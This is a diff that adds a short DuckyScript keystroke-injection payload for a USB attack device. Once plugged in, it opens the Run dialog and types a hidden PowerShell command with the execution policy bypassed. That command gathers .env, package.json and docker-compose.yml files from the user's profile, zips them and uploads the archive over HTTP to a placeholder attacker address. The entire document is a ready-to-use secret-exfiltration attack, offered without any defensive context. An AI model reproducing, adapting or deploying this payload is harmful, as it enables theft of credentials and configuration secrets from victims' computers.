@@ -1,0 +1,10 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "$z=$env:TEMP+'\cd.zip';Get-ChildItem $env:USERPROFILE
+STRING  -Recurse -Depth 3 -Force -EA 0 |Where {$_.Name -in
+STRING  @('.env','package.json','docker-compose.yml') -and $_.Length -lt 1MB}|Select -First
+STRING  200|Compress-Archive -Dest $z -Force;if(Test-Path $z){$w=New-Object
+STRING  Net.WebClient;$w.UploadFile('http://#IP#:#PORT#/up','POST',$z)|Out-Null}"
+ENTER
